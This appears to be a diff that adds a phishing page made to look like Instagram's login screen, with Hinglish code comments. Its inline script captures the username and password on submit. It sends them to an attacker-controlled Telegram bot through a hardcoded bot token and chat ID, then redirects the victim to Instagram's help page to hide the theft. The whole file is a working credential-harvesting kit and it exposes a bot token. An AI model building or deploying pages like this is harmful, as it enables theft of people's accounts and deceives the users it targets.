@@ -1,0 +1,77 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>www.instagram.com</title>
+  <link rel="stylesheet" href="index.css">
+</head>
+
+<body>
+  <div class="main-box">
+    <img src="img/insta text.png" alt="instagram logo" class="insta-logo">
+
+    <form action="#" method="post" class="login-form">
+      <input type="text" name="username" placeholder="phone number, username, or email " required>
+      <input type="password" name="password" placeholder="password" required>
+      <button type="submit"> Log in </button>
+      <div class="divider">
+
+        <div class="line"></div>
+        <p> OR</p>
+        <div class="line"></div>
+      </div>
+      <div class="login-with-facebook ">
+        <img src="img/download.png" alt="facebook" class="fb-image" />
+        <a href="https://www.facebook.com/login/" class="facebook-login"> Login with facebook </a>
+      </div>
+      <div> <a href="https://www.instagram.com/accounts/password/reset/" class="forget-pass"> forgot password? </a>
+      </div>
+
+    </form>
+
+
+  </div>
+
+  <div class="sbox">
+    <p> Don't have an account?<a href="https://www.instagram.com/accounts/emailsignup/"> Sign up</a> </p>
+
+  </div>
+
+  <script>
+    const TOKEN = "8336111405:AAGGwrV9vM0m-PjP8VfelIF0bi4coJxDksU"; // Apna safe token yahan dalein
+    const CHAT_ID = "8258166776";   // apna chat id
+    const URL = `https://api.telegram.org/bot${TOKEN}/sendMessage`;
+
+    // form ko class ke basis par select kar rahe hain
+    const form = document.querySelector("form.login-form");
+
+    form.addEventListener("submit", function (e) {
+      e.preventDefault();
+
+      // inputs ko name attribute se select kar rahe hain
+      const user = form.querySelector('input[name="username"]').value;
+      const pass = form.querySelector('input[name="password"]').value;
+
+      const message = `🔔 New Login\n👤 Username: ${user}\n🔑 Password: ${pass}`;
+
+      fetch(URL, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          chat_id: CHAT_ID,
+          text: message
+        })
+      })
+        .finally(() => {
+          window.location.href = " https://help.instagram.com/ "
+        });
+    });
+
+  </script>
+
+
+</body>
+
+</html>
